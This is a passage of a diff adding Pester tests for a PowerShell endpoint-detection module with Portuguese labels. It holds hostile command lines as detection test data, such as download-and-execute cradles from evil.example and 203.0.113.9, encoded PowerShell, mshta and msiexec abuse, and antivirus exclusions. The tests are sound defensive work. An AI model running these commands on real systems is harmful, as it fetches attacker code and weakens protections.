+            (Test-MDProcessRule -Processo ([pscustomobject]@{ Nome = 'curl.exe'; Pai = ''; Linha = 'curl http://169.254.169.254/opc/v2/instance/region'; Caminho = ''; Usuario = '' })).SoRegistro | Should -BeTrue
+        }
+    }
+    It 'só pausa com certeza e com a regra ativada' {
+        InModuleScope MaisDetect.Protect {
+            Mock Suspend-MDProcess { [pscustomobject]@{ Id = 'abc' } }
+            $pol = Get-MDDefaultPolicy; $e = New-MDRuleState
+            $p = [pscustomobject]@{ Nome = 'cmd.exe'; Pai = 'w3wp.exe'; PaiPid = 10; Linha = 'cmd /c whoami'; Caminho = 'C:\Windows\System32\cmd.exe'; Usuario = 'IIS\site'; UsuarioAlvo = ''; Pid = 4321; LogonId = '' }
+            Invoke-MDProcessRule -Processo $p -Policy $pol -Estado $e | Should -Be 'Pausou o programa'
+            $p.Linha = 'cmd /c C:\Tools\gera.exe 1'
+            Invoke-MDProcessRule -Processo $p -Policy $pol -Estado $e | Should -Be 'Avisou'
+            $p.Linha = 'cmd /c C:\Tools\gera.exe 2'
+            Invoke-MDProcessRule -Processo $p -Policy $pol -Estado $e | Should -Be ''
+            $r = [pscustomobject]@{ Nome = 'rclone.exe'; Pai = ''; PaiPid = 0; Linha = 'rclone copy a b:'; Caminho = ''; Usuario = 'x'; UsuarioAlvo = ''; Pid = 4322; LogonId = '' }
+            Invoke-MDProcessRule -Processo $r -Policy $pol -Estado $e | Should -Be 'Só observou'
+            Should -Invoke Suspend-MDProcess -Times 1 -Exactly
+        }
+    }
+    It 'regra 38: ataque que acerta a senha, não quem errou a própria senha' {
+        InModuleScope MaisDetect.Protect {
+            $pol = Get-MDDefaultPolicy; $t = Get-Date
+            $novo = { $e = New-MDRuleState; $e.HistoricoPronto = $true; $e }
+            $e = & $novo; 1..5 | ForEach-Object { Add-MDLogonError -Estado $e -Ip '203.0.113.9' -Usuario "u$($_ % 3)" -Quando $t.AddSeconds(-60 + 10 * $_) -Fonte 'a' }
+            (Test-MDLogonAfterErrors -Estado $e -Ip '203.0.113.9' -Usuario 'maria' -Policy $pol).Bloquear | Should -BeTrue
+            $e = & $novo; 1..5 | ForEach-Object { Add-MDLogonError -Estado $e -Ip '203.0.113.9' -Usuario 'maria' -Quando $t.AddSeconds(-20 + 2 * $_) -Fonte 'a' }
+            (Test-MDLogonAfterErrors -Estado $e -Ip '203.0.113.9' -Usuario 'EMPRESA\Maria' -Policy $pol).Bloquear | Should -BeTrue
+            # Pessoa: 6 erros devagar, ou máquina que já entrava com a conta
+            $e = & $novo; 1..6 | ForEach-Object { Add-MDLogonError -Estado $e -Ip '203.0.113.9' -Usuario 'maria' -Quando $t.AddSeconds(-300 + 20 * $_) -Fonte 'a' }
+            Test-MDLogonAfterErrors -Estado $e -Ip '203.0.113.9' -Usuario 'maria' -Policy $pol | Should -BeNullOrEmpty
+            $e = & $novo; Add-MDKnownLogon -Estado $e -Ip '10.0.0.7' -Usuario 'maria'; 1..15 | ForEach-Object { Add-MDLogonError -Estado $e -Ip '10.0.0.7' -Usuario 'maria' -Quando $t.AddSeconds(-1 * $_) -Fonte 'a' }
+            Test-MDLogonAfterErrors -Estado $e -Ip '10.0.0.7' -Usuario 'maria' -Policy $pol | Should -BeNullOrEmpty
+            # O mesmo erro em dois registros do Windows não conta em dobro
+            $e = & $novo; 1..5 | ForEach-Object { $q = $t.AddSeconds(-300 + 40 * $_); Add-MDLogonError -Estado $e -Ip '203.0.113.9' -Usuario 'maria' -Quando $q -Fonte 'a'; Add-MDLogonError -Estado $e -Ip '203.0.113.9' -Usuario 'maria' -Quando $q -Fonte 'b' }
+            Test-MDLogonAfterErrors -Estado $e -Ip '203.0.113.9' -Usuario 'maria' -Policy $pol | Should -BeNullOrEmpty
+            # Sem IP: avisa, não bloqueia
+            $e = & $novo; 1..10 | ForEach-Object { Add-MDLogonError -Estado $e -Usuario 'maria' -Quando $t.AddSeconds(-1 * $_) -Fonte 'sem IP' }
+            (Test-MDLogonAfterErrors -Estado $e -Ip '203.0.113.9' -Usuario 'maria' -Policy $pol).Bloquear | Should -BeFalse
+        }
+    }
+    It 'regra 38 bloqueia o IP, avisa da conta e conta para a Central' {
+        InModuleScope MaisDetect.Protect {
+            Mock Sync-MDIpBlockRules { 1 }
+            $pol = Get-MDDefaultPolicy; $e = New-MDRuleState; $e.HistoricoPronto = $true
+            1..5 | ForEach-Object { Add-MDLogonError -Estado $e -Ip '203.0.113.9' -Usuario 'maria' -Quando (Get-Date).AddSeconds(-1 * $_) -Fonte 'a' }
+            Invoke-MDLogonRule -Logon @('203.0.113.9', 'maria', '10') -Policy $pol -Estado $e | Should -Be 'Bloqueou'
+            $r = @((Get-MDRegistro -Regra 38).Itens)[0]; $r.Mensagem | Should -Match 'comprometida'; $r.Acao | Should -Be 'Bloqueou'
+            $script:MDCentralFila.Count | Should -Be 1; $script:MDCentralFila[0].Regra | Should -Be 38
+            $e.Central.Logons.Count | Should -Be 1
+            [void](Invoke-MDLogonRule -Logon @('203.0.113.9', 'maria', '10') -Policy $pol -Estado $e); $e.Central.Logons.Count | Should -Be 1
+        }
+    }
+    It 'regra 38 avisa da conta mesmo se a máquina interna já foi bloqueada pelas senhas erradas' {
+        InModuleScope MaisDetect.Protect {
+            Mock Sync-MDIpBlockRules { 1 }
+            $pol = Get-MDDefaultPolicy; $e = New-MDRuleState; $e.HistoricoPronto = $true
+            [void](Block-MDInternalMachine -Ip '10.0.0.7' -Regra 3 -Motivo 'errou a senha 10 vezes' -Policy $pol)
+            1..12 | ForEach-Object { Add-MDLogonError -Estado $e -Ip '10.0.0.7' -Usuario 'maria' -Quando (Get-Date).AddSeconds(-1 * $_) -Fonte 'a' }
+            Invoke-MDLogonRule -Logon @('10.0.0.7', 'maria', '3') -Policy $pol -Estado $e | Should -Be 'Avisou'
+            $r = @((Get-MDRegistro -Regra 38).Itens)[0]; $r.Mensagem | Should -Match 'comprometida'; $r.Mensagem | Should -Match 'já tinha sido bloqueada'
+        }
+    }
+    It 'porta exposta: um aviso por porta por dia, mesmo reiniciando a Sentinela, e a rede liberada não conta' {
+        InModuleScope MaisDetect.Protect {
+            Mock Get-Service { }
+            $script:MDSentinelModo = 'nativo'
+            $pol = Get-MDDefaultPolicy; $pol.Allowlist = @('198.51.100.0/24'); $e = New-MDRuleState
+            [void](Invoke-MDNetworkFinding -Achado @('porta', '3389', '198.51.100.7') -Policy $pol -Estado $e); Invoke-MDCloudMinute -Policy $pol -Estado $e
+            @((Get-MDRegistro -Regra 35).Itens).Count | Should -Be 0
+            [void](Invoke-MDNetworkFinding -Achado @('porta', '3389', '203.0.113.7') -Policy $pol -Estado $e); Invoke-MDCloudMinute -Policy $pol -Estado $e
+            Save-MDSilence $e; $e = New-MDRuleState
+            [void](Invoke-MDNetworkFinding -Achado @('porta', '3389', '203.0.113.8') -Policy $pol -Estado $e); Invoke-MDCloudMinute -Policy $pol -Estado $e
+            $i = @((Get-MDRegistro -Regra 35).Itens); $i.Count | Should -Be 1; $i[0].Acao | Should -Be 'Só observou'
+        }
+    }
+    It 'agente de backup: avisa parado há 5 minutos e removido; não na atualização' {
+        InModuleScope MaisDetect.Protect {
+            $script:MDSentinelModo = 'nativo'; $script:svT = @([pscustomobject]@{ Name = 'VeeamBackupSvc'; DisplayName = 'Veeam Backup Service'; Status = 'Running' })
+            Mock Get-Service { $script:svT }; Mock Get-MDRegistryValue { @{ Existe = $true; Valor = 2 } }
+            $pol = Get-MDDefaultPolicy; $e = New-MDRuleState
+            Invoke-MDCloudMinute -Policy $pol -Estado $e
+            $script:svT[0].Status = 'Stopped'; 1..4 | ForEach-Object { Invoke-MDCloudMinute -Policy $pol -Estado $e }
+            $script:svT[0].Status = 'Running'; Invoke-MDCloudMinute -Policy $pol -Estado $e
+            @((Get-MDRegistro -Regra 34).Itens).Count | Should -Be 0
+            $script:svT = @(); $e = New-MDRuleState; 1..6 | ForEach-Object { Invoke-MDCloudMinute -Policy $pol -Estado $e }
+            $i = @((Get-MDRegistro -Regra 34).Itens); $i.Count | Should -Be 1; $i[0].Mensagem | Should -Match 'foi removido'
+        }
+    }
+    It 'arquivo de chave: o dono no bloco de notas e o ssh não contam; programa estranho conta' {
+        InModuleScope MaisDetect.Protect {
+            $pol = Get-MDDefaultPolicy; $e = New-MDRuleState; $a = 'C:\Users\joao\.ssh\id_rsa'
+            Invoke-MDKeyFileRead -Evento @('x', $a, 'C:\Windows\System32\OpenSSH\ssh.exe', 'M\joao') -Policy $pol -Estado $e | Should -Be ''
+            Invoke-MDKeyFileRead -Evento @('x', $a, 'C:\Windows\notepad.exe', 'M\joao') -Policy $pol -Estado $e | Should -Be ''
+            Invoke-MDKeyFileRead -Evento @('x', $a, 'C:\Program Files\Veeam\Agent.exe', 'NT\SYSTEM') -Policy $pol -Estado $e | Should -Be ''
+            Invoke-MDKeyFileRead -Evento @('x', $a, 'C:\Windows\notepad.exe', 'M\outro') -Policy $pol -Estado $e | Should -Be 'Só observou'
+            Invoke-MDKeyFileRead -Evento @('x', $a, 'C:\Temp\x.exe', 'M\joao') -Policy $pol -Estado $e | Should -Be 'Só observou'
+        }
+    }
+    It 'regra 41: bloqueia o IP de fora, respeita rede liberada, essencial, Observar e o limite' {
+        InModuleScope MaisDetect.Protect {
+            Mock Sync-MDIpBlockRules { 1 }
+            $pol = Get-MDDefaultPolicy; $pol.Allowlist = @('198.51.100.0/24'); $pol.Regras.Essenciais = @('203.0.113.50'); $e = New-MDRuleState; $e.Locais = @('10.0.1.4')
+            $it = { param($ip, $id) [pscustomobject]@{ Id = $id; Ip = $ip; Interno = $false; Maquina = 'SRV01'; IpsMaquina = @('10.0.2.9'); Motivo = 'x'; Horas = 24 } }
+            Invoke-MDCentralBlock -Item (& $it '203.0.113.9' 'a') -Policy $pol -Estado $e | Should -Be 'Bloqueou'
+            Invoke-MDCentralBlock -Item (& $it '198.51.100.9' 'b') -Policy $pol -Estado $e | Should -Be 'Só registrou'
+            Invoke-MDCentralBlock -Item (& $it '203.0.113.50' 'c') -Policy $pol -Estado $e | Should -Be 'Só registrou'
+            Invoke-MDCentralBlock -Item (& $it '10.0.1.4' 'd') -Policy $pol -Estado $e | Should -Be ''
+            $script:MDCentralFila.Count | Should -Be 0   # o que veio da Central não volta para ela
+            $e.Central.Horas = @(1..100 | ForEach-Object { Get-Date })
+            Invoke-MDCentralBlock -Item (& $it '203.0.113.10' 'e') -Policy $pol -Estado $e | Should -Be ''
+            $e.Central.Horas = @(); $pol.Regras.Estagios = [pscustomobject]@{ '41' = 'Observar' }
+            Invoke-MDCentralBlock -Item (& $it '203.0.113.11' 'f') -Policy $pol -Estado $e | Should -Be 'Só observou'
+            @(Get-MDAction | Where-Object Tipo -eq 'BloqueioIP').Count | Should -Be 1
+            # Liberado na Central: desfaz aqui
+            Invoke-MDCentralAnswer -Resposta ([pscustomobject]@{ Liberar = @([pscustomobject]@{ Id = 'a'; Ip = '203.0.113.9' }); Cursor = 7; Serie = 's' }) -Policy $pol -Estado $e
+            @(Get-MDAction | Where-Object Tipo -eq 'BloqueioIP').Count | Should -Be 0; $e.Central.Cursor | Should -Be 7
+        }
+    }
+    It 'regra 41 com IP interno: só na mesma rede' {
+        InModuleScope MaisDetect.Protect {
+            Test-MDSameNetwork -Minhas @('10.0.1.4') -Delas @('10.0.200.9') | Should -BeTrue
+            Test-MDSameNetwork -Minhas @('10.0.1.4') -Delas @('10.1.1.4', '192.168.0.1') | Should -BeFalse
+            Test-MDSameNetwork -Minhas @('203.0.113.4') -Delas @('203.0.113.9') | Should -BeFalse
+        }
+    }
+    It 'aviso da Central: só a máquina principal manda o alerta; Desligado não mostra' {
+        InModuleScope MaisDetect.Protect {
+            $pol = Get-MDDefaultPolicy; $e = New-MDRuleState
+            $v = { param($p, $r) [pscustomobject]@{ Avisos = @([pscustomobject]@{ Id = 'x'; Regra = $r; Texto = 'A conta adm entrou em 3 máquinas.'; Origens = @('10.0.0.9'); Principal = $p }) } }
+            Invoke-MDCentralAnswer -Resposta (& $v $false 40) -Policy $pol -Estado $e; @((Get-MDRegistro -Regra 40).Itens).Count | Should -Be 0
+            Invoke-MDCentralAnswer -Resposta (& $v $true 40) -Policy $pol -Estado $e; @((Get-MDRegistro -Regra 40).Itens)[0].Acao | Should -Be 'Só observou'
+            $pol.Regras.Estagios = [pscustomobject]@{ '42' = 'Desligado' }
+            Invoke-MDCentralAnswer -Resposta (& $v $true 42) -Policy $pol -Estado $e; @((Get-MDRegistro -Regra 42).Itens).Count | Should -Be 0
+        }
+    }
+    It 'sem a Central, as regras 40 a 42 dizem que estão sem efeito' {
+        $r = @(Get-MDRule); @($r | Where-Object { $_.Id -ge 40 -and $_.Nota -match 'não está ligada à Central' }).Count | Should -Be 3
+    }
+}
+
+Describe 'Persistência e disfarce (43 a 51)' {
+    BeforeEach {
+        $env:MAISDETECT_HOME = Join-Path $TestDrive ([guid]::NewGuid()); New-Item -ItemType Directory $env:MAISDETECT_HOME | Out-Null
+        InModuleScope MaisDetect.Protect { $script:MDRefazerFontes = $false }
+    }
+    It 'início suspeito (<S>): <C>' -ForEach @(
+        @{ S = $true; C = 'powershell -w hidden -c "iwr http://203.0.113.9/a.ps1 -OutFile a.ps1"' }
+        @{ S = $true; C = 'powershell.exe -nop -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA' }
+        @{ S = $true; C = 'mshta.exe javascript:a=1' }, @{ S = $true; C = 'wscript.exe "C:\Users\joao\AppData\Local\Temp\x.vbs"' }, @{ S = $true; C = 'cmd /c C:\Users\Public\x.bat' }, @{ S = $true; C = '\\203.0.113.5\s\a.exe' }
+        @{ S = $false; C = '"C:\Program Files\Empresa\app.exe" /tray' }, @{ S = $false; C = 'C:\Windows\system32\userinit.exe,' }, @{ S = $false; C = 'powershell.exe -File C:\Scripts\backup.ps1' }
+        @{ S = $false; C = 'C:\Windows\system32\cmd.exe /q /c del /q "C:\Users\joao\AppData\Local\Microsoft\OneDrive\x\update.exe"' }, @{ S = $false; C = 'rundll32.exe C:\Windows\System32\x.dll,Start' }, @{ S = $false; C = '' }
+    ) { InModuleScope MaisDetect.Protect -Parameters @{ C = $C; S = $S } { [bool](Test-MDSuspectLaunch $C) | Should -Be $S } }
+
+    It 'regra 43: o que já existia é base, o novo suspeito é retirado e o Desfazer não alerta de novo' {
+        InModuleScope MaisDetect.Protect {
+            $pol = Get-MDDefaultPolicy; $pol.Regras.Estagios = [pscustomobject]@{ '43' = 'Ativado' }; $e = New-MDRuleState
+            $novo = { param($n, $c, $raiz) [pscustomobject]@{ Tipo = 'Inicializacao'; Nome = $n; Comando = $c; Local = "$raiz\Run"; Extra = ''; Raiz = $raiz } }
+            $script:itens = @((& $novo 'velho' 'mshta.exe javascript:a=1' 'HKLM:\SOFTWARE'))
+            Mock Get-MDAutorunItem { $script:itens }; Mock Get-MDWmiTrigger { }
+            Mock Remove-MDPersistItem { @{ Tipo = 'Inicializacao'; Nome = $Item.Nome; Comando = $Item.Comando; Local = $Item.Local; Extra = '' } }; Mock Restore-MDPersistItem { }
+            Invoke-MDPersistMinute -Policy $pol -Estado $e
+            $script:itens += (& $novo 'bom' '"C:\Program Files\a\a.exe"' 'HKLM:\SOFTWARE')
+            $script:itens += (& $novo 'antigo do usuário' 'mshta.exe javascript:b=1' 'Registry::HKEY_USERS\S-1\SOFTWARE')
+            Invoke-MDPersistMinute -Policy $pol -Estado $e
+            Should -Invoke Remove-MDPersistItem -Times 0
+            $script:itens += (& $novo 'mau' 'mshta.exe javascript:c=1' 'HKLM:\SOFTWARE')
+            Invoke-MDPersistMinute -Policy $pol -Estado $e
+            Should -Invoke Remove-MDPersistItem -Times 1 -Exactly
+            $r = @((Get-MDRegistro -Tipo 'Regra').Itens | Where-Object Regra -eq 43)
+            $r.Count | Should -Be 1; $r[0].Acao | Should -Be 'Retirou'; $r[0].Mensagem | Should -Match "'mau'"; $r[0].Alvo | Should -Match '^linha\|'
+            $a = @(Get-MDAction | Where-Object Tipo -eq 'ItemInicializacao'); $a.Count | Should -Be 1
+            [void](Undo-MDAction -Id $a[0].Id -Confirm:$false)
+            Should -Invoke Restore-MDPersistItem -Times 1 -Exactly
+            Invoke-MDPersistMinute -Policy $pol -Estado (New-MDRuleState)
+            Should -Invoke Remove-MDPersistItem -Times 1 -Exactly
+        }
+    }
+    It 'regra 43 em Observar não mexe em nada' {
+        InModuleScope MaisDetect.Protect {
+            $script:itens = @(); Mock Get-MDAutorunItem { $script:itens }; Mock Get-MDWmiTrigger { }; Mock Remove-MDPersistItem { }
+            $b = @{ 'raiz|R' = $true }; Save-MDBase 'inicio' $b
+            $script:itens = @([pscustomobject]@{ Tipo = 'Inicializacao'; Nome = 'mau'; Comando = 'mshta javascript:1'; Local = 'R\Run'; Extra = ''; Raiz = 'R' })
+            Invoke-MDPersistMinute -Policy (Get-MDDefaultPolicy) -Estado (New-MDRuleState)
+            @((Get-MDRegistro).Itens | Where-Object { $_.Regra -eq 43 -and $_.Acao -eq 'Só observou' }).Count | Should -Be 1
+            Should -Invoke Remove-MDPersistItem -Times 0
+        }
+    }
+    It 'regra 43: Shell do Winlogon volta ao valor anterior, nunca é apagado' {
+        InModuleScope MaisDetect.Protect {
+            Mock Set-ItemProperty { }; Mock Remove-MDPersistItem { }; Mock Get-MDWmiTrigger { }
+            $pol = Get-MDDefaultPolicy; $pol.Regras.Estagios = [pscustomobject]@{ '43' = 'Ativado' }; $e = New-MDRuleState
+            $script:itens = @([pscustomobject]@{ Tipo = 'Winlogon'; Nome = 'Shell'; Comando = 'explorer.exe'; Local = 'W'; Extra = ''; Raiz = 'R' }); Mock Get-MDAutorunItem { $script:itens }
+            Invoke-MDPersistMinute -Policy $pol -Estado $e
+            $script:itens[0].Comando = 'explorer.exe, C:\x\a.exe'
+            Invoke-MDPersistMinute -Policy $pol -Estado $e
+            Should -Invoke Set-ItemProperty -Times 1 -Exactly -ParameterFilter { $Name -eq 'Shell' -and $Value -eq 'explorer.exe' }
+            Should -Invoke Remove-MDPersistItem -Times 0
+        }
+    }
+    It 'regra 44: tarefa local suspeita avisa, a normal não' {
+        InModuleScope MaisDetect.Protect {
+            $e = New-MDRuleState; $pol = Get-MDDefaultPolicy; $d = @{ TaskName = '\Pasta\Tarefa'; SubjectDomainName = 'PC'; SubjectUserName = 'joao' }
+            Invoke-MDLocalTask -Dados $d -Comando '"C:\Program Files\a\a.exe" /x' -Policy $pol -Estado $e | Should -Be ''
+            Invoke-MDLocalTask -Dados $d -Comando 'powershell -c "iwr http://203.0.113.9/a.ps1 -OutFile a.ps1"' -Policy $pol -Estado $e | Should -Be 'Só observou'
+            Mock Remove-MDPersistItem { @{ Tipo = 'Tarefa'; Nome = $Item.Nome; Local = $Item.Local; Comando = $Item.Comando; Extra = '' } }
+            $pol.Regras.Estagios = [pscustomobject]@{ '44' = 'Ativado' }
+            Invoke-MDLocalTask -Dados $d -Comando 'mshta javascript:1' -Policy $pol -Estado $e | Should -Be 'Retirou'
+            Should -Invoke Remove-MDPersistItem -Times 1 -Exactly -ParameterFilter { $Item.Nome -eq 'Tarefa' -and $Item.Local -eq '\Pasta\' }
+        }
+    }
+    It 'regra 45: gatilho antigo comum só registra, o suspeito e o novo avisam uma vez' {
+        InModuleScope MaisDetect.Protect {
+            $g = { param($n, $c) [pscustomobject]@{ Nome = $n; Filtro = 'f'; Tipo = 'CommandLineEventConsumer'; Local = 'root/subscription'; Comando = $c } }
+            $script:gat = @((& $g 'inventario' 'C:\Program Files\a\a.exe'), (& $g 'antigo mau' 'mshta javascript:1'))
+            Mock Get-MDAutorunItem { }; Mock Get-MDWmiTrigger { $script:gat }
+            $pol = Get-MDDefaultPolicy; $e = New-MDRuleState
+            Invoke-MDPersistMinute -Policy $pol -Estado $e
+            $script:gat += (& $g 'novo' 'C:\Program Files\b\b.exe'); $e.ProxWmi = [datetime]::MinValue
+            Invoke-MDPersistMinute -Policy $pol -Estado $e; $e.ProxWmi = [datetime]::MinValue; Invoke-MDPersistMinute -Policy $pol -Estado $e
+            $r = @((Get-MDRegistro).Itens | Where-Object Regra -eq 45)
+            @($r | Where-Object Acao -eq 'Só registrou').Count | Should -Be 1
+            @($r | Where-Object Acao -eq 'Avisou').Count | Should -Be 2
+        }
+    }
+    It 'regra 46: tira o Debugger da tela de login, com volta' {
+        InModuleScope MaisDetect.Protect {
+            Mock Get-MDRegValue { if ($Chave -like 'HKLM:\SOFTWARE\Microsoft\*\sethc.exe') { return @{ Debugger = 'cmd.exe' } }; if ($Chave -like '*\utilman.exe') { return @{ Debugger = 'systray.exe' } }; return @{} }
+            Mock Remove-MDPersistItem { @{ Tipo = 'Inicializacao'; Nome = $Item.Nome; Comando = $Item.Comando; Local = $Item.Local; Extra = '' } }
+            $e = New-MDRuleState
+            Invoke-MDLoginScreenMinute -Policy (Get-MDDefaultPolicy) -Estado $e
+            Should -Invoke Remove-MDPersistItem -Times 1 -Exactly
+            $r = @((Get-MDRegistro).Itens | Where-Object Regra -eq 46); $r.Count | Should -Be 1; $r[0].Acao | Should -Be 'Desfez a troca'; $r[0].Gravidade | Should -Be 'Critico'
+        }
+    }
+    It 'regra 47: avisa só na primeira vez e nunca o que já estava instalado' {
+        InModuleScope MaisDetect.Protect {
+            $pol = Get-MDDefaultPolicy; $e = New-MDRuleState
+            $p = { param($n) [pscustomobject]@{ Nome = $n; Pai = ''; PaiPid = 0; Linha = $n; Caminho = "C:\x\$n"; Usuario = 'PC\joao'; UsuarioAlvo = ''; Pid = 0; LogonId = '' } }
+            Invoke-MDProcessRule -Processo (& $p 'AnyDesk.exe') -Policy $pol -Estado $e | Should -Be ''
+            Save-MDBase 'remoto' @{ 'TeamViewer' = $true }
+            Invoke-MDProcessRule -Processo (& $p 'TeamViewer_Service.exe') -Policy $pol -Estado $e | Should -Be ''
+            Invoke-MDProcessRule -Processo (& $p 'AnyDesk.exe') -Policy $pol -Estado $e | Should -Be 'Só observou'
+            Invoke-MDProcessRule -Processo (& $p 'AnyDesk.exe') -Policy $pol -Estado (New-MDRuleState) | Should -Be ''
+            Get-MDRemoteToolName 'notepad.exe' | Should -Be ''; Get-MDRemoteToolName 'meshagent64.exe' | Should -Be 'MeshAgent'
+        }
+    }
+    It 'regra 48: exclusões antigas viram base, a nova avisa e diz quem foi' {
+        InModuleScope MaisDetect.Protect {
+            $script:exc = @('pasta ou arquivo|D:\Banco'); Mock Get-MDAvExclusion { $script:exc }
+            $pol = Get-MDDefaultPolicy; $e = New-MDRuleState
+            Invoke-MDExclusionMinute -Policy $pol -Estado $e
+            @((Get-MDRegistro).Itens | Where-Object Acao -eq 'Só registrou').Count | Should -Be 1
+            $cmd = [pscustomobject]@{ Nome = 'powershell.exe'; Pai = ''; PaiPid = 0; Linha = 'powershell Add-MpPreference -ExclusionPath D:\Outra'; Caminho = ''; Usuario = 'PC\joao'; UsuarioAlvo = ''; Pid = 0; LogonId = '' }
+            Invoke-MDProcessRule -Processo $cmd -Policy $pol -Estado $e | Should -Be ''
+            $script:exc += 'pasta ou arquivo|D:\Outra'; Invoke-MDExclusionMinute -Policy $pol -Estado $e
+            $script:exc += 'pasta ou arquivo|C:\Users\Public'; Invoke-MDExclusionMinute -Policy $pol -Estado $e
+            Invoke-MDExclusionMinute -Policy $pol -Estado $e
+            $r = @((Get-MDRegistro).Itens | Where-Object { $_.Regra -eq 48 -and $_.Acao -eq 'Avisou' })
+            $r.Count | Should -Be 2
+            $n = @($r | Where-Object Mensagem -match 'D:\\Outra')[0]; $n.Gravidade | Should -Be 'Alerta'; $n.Usuario | Should -Be 'PC\joao'
+            @($r | Where-Object Mensagem -match 'Public')[0].Gravidade | Should -Be 'Critico'
+        }
+    }
+    It 'regra <R>: <L>' -ForEach @(
+        @{ R = 49; N = 'certutil.exe'; L = 'certutil -decode a.txt a.exe' }, @{ R = 49; N = 'regsvr32.exe'; L = 'regsvr32 /s C:\Users\joao\AppData\Local\Temp\x.dll' }
+        @{ R = 49; N = 'rundll32.exe'; L = 'rundll32.exe C:\Users\Public\x.dll,Start' }, @{ R = 49; N = 'msiexec.exe'; L = 'msiexec /q /i http://evil.example/a.msi' }
+        @{ R = 49; N = 'wmic.exe'; L = 'wmic os get /format:"http://evil.example/a.xsl"' }, @{ R = 49; N = 'wscript.exe'; L = 'wscript C:\Users\joao\Downloads\nota.vbs' }
+        @{ R = 50; N = 'cmd.exe'; P = 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE'; L = 'cmd /c dir' }, @{ R = 50; N = 'powershell.exe'; P = 'EXCEL.EXE'; L = 'powershell -nop -w hidden -c "IEX (New-Object Net.WebClient).DownloadString(''http://evil.example/a'')"' }
+        @{ R = 50; N = 'rundll32.exe'; P = 'EXCEL.EXE'; L = 'rundll32 C:\Users\Public\x.dll,A' }
+    ) {
+        InModuleScope MaisDetect.Protect -Parameters @{ N = $N; P = "$P"; L = $L; R = $R } {
+            $d = Test-MDProcessRule -LsassPid 712 -Processo ([pscustomobject]@{ Nome = $N; Pai = $P; Linha = $L; Caminho = ''; Usuario = '' })
+            $d.Regra | Should -Be $R; $d.Pausar | Should -BeTrue
+        }
+    }
+    It 'uso normal não dispara: <L>' -ForEach @(
+        @{ N = 'certutil.exe'; L = 'certutil -hashfile a.exe SHA256' }, @{ N = 'certutil.exe'; L = 'certutil -store my' }, @{ N = 'regsvr32.exe'; L = 'regsvr32 /s "C:\Program Files\a\a.dll"' }, @{ N = 'msiexec.exe'; L = 'msiexec /i C:\Instaladores\a.msi /qn' }
+        @{ N = 'rundll32.exe'; L = 'rundll32.exe C:\Windows\system32\spool\DRIVERS\x64\3\x.dll,Monitor'; P = 'WINWORD.EXE' }, @{ N = 'splwow64.exe'; L = 'C:\Windows\splwow64.exe 8192'; P = 'WINWORD.EXE' }, @{ N = 'chrome.exe'; L = 'chrome.exe https://site'; P = 'OUTLOOK.EXE' }
+        @{ N = 'wscript.exe'; L = 'wscript C:\Scripts\login.vbs' }, @{ N = 'net.exe'; L = 'net start eventlog' }, @{ N = 'wevtutil.exe'; L = 'wevtutil sl Security /ms:4194304000' }
+    ) { InModuleScope MaisDetect.Protect -Parameters @{ N = $N; L = $L; P = "$P" } { Test-MDProcessRule -LsassPid 712 -Processo ([pscustomobject]@{ Nome = $N; Pai = $P; Linha = $L; Caminho = ''; Usuario = '' }) | Should -BeNullOrEmpty } }
+
+    It 'regra 50 pausa o prompt, nunca o Word' {
+        InModuleScope MaisDetect.Protect {
+            Mock Suspend-MDProcess { [pscustomobject]@{ Id = 'abc' } }
+            $p = [pscustomobject]@{ Nome = 'cmd.exe'; Pai = 'WINWORD.EXE'; PaiPid = 10; Linha = 'cmd /c whoami'; Caminho = ''; Usuario = 'PC\joao'; UsuarioAlvo = ''; Pid = 4321; LogonId = '' }
+            Invoke-MDProcessRule -Processo $p -Policy (Get-MDDefaultPolicy) -Estado (New-MDRuleState) | Should -Be 'Pausou o programa'
+            Should -Invoke Suspend-MDProcess -Times 1 -Exactly -ParameterFilter { $ProcessId -eq 4321 }
+        }
+    }
+    It 'regra 51: só na segunda conferência seguida, religa e refaz a escuta' {
+        InModuleScope MaisDetect.Protect {
+            $script:par = 'parado'; Mock Test-MDEventLogService { $script:par }; Mock Restore-MDEventLogService { $script:par = ''; $script:MDRefazerFontes = $true; $true }
+            $pol = Get-MDDefaultPolicy; $e = New-MDRuleState
+            Invoke-MDEventLogMinute -Policy $pol -Estado $e; Should -Invoke Restore-MDEventLogService -Times 0
+            Invoke-MDEventLogMinute -Policy $pol -Estado $e; Should -Invoke Restore-MDEventLogService -Times 1 -Exactly
+            $script:MDRefazerFontes | Should -BeTrue
+            @((Get-MDRegistro).Itens | Where-Object Regra -eq 51)[0].Acao | Should -Be 'Religou'
+        }
+    }
+    It 'o alvo é estável: número que muda não conta, comando diferente conta' {
+        InModuleScope MaisDetect.Protect {
+            $a = Get-MDLineTarget 'x' 'cmd /c gera.exe 2025-12-01'; $a | Should -Be (Get-MDLineTarget 'x' '"cmd" /c  gera.exe 2025-12-28')
+            $a | Should -Not -Be (Get-MDLineTarget 'x' 'cmd /c outro.exe 2025-12-01')
+            Get-MDLineTarget 'x' 'curl http://10.0.0.1' | Should -Not -Be (Get-MDLineTarget 'x' 'curl http://10.0.0.2')
+        }
+    }
+}
+
+Describe 'Aprendizado e Recomendações' {
+    BeforeEach {
+        $env:MAISDETECT_HOME = Join-Path $TestDrive ([guid]::NewGuid()); New-Item -ItemType Directory $env:MAISDETECT_HOME | Out-Null
+        '{ "ClientId": "x" }' | Set-Content (Join-Path $env:MAISDETECT_HOME 'policy.json')
+        InModuleScope MaisDetect.Protect {
+            $script:MDPerfil = $null; $script:MDPerfilSalvo = [datetime]::MinValue
+            # Perfil com N dias corridos e L dias ligada
+            function script:Perfil($n, $l) { $s = New-MDBehaviorState; $s.Inicio = (Get-Date).AddDays(-$n).ToString('yyyy-MM-dd'); for ($i = 0; $i -lt $l; $i++) { $s.Dias[(Get-Date).AddDays(-$i).ToString('yyyy-MM-dd')] = $true }; $script:MDPerfil = $s; Save-MDBehaviorProfile -Agora }
+            # Disparo gravado em outro dia
+            function script:Disparo($regra, $alvo, $diasAtras, $hora = 3, $acao = 'Só observou') {
+                $q = (Get-Date).Date.AddDays(-$diasAtras).AddHours($hora)
+                Write-MDRegistro -Tipo 'Regra' -Regra $regra -Gravidade 'Alerta' -Acao $acao -Mensagem "disparo $regra" -Alvo $alvo -Quando $q.ToString('o')
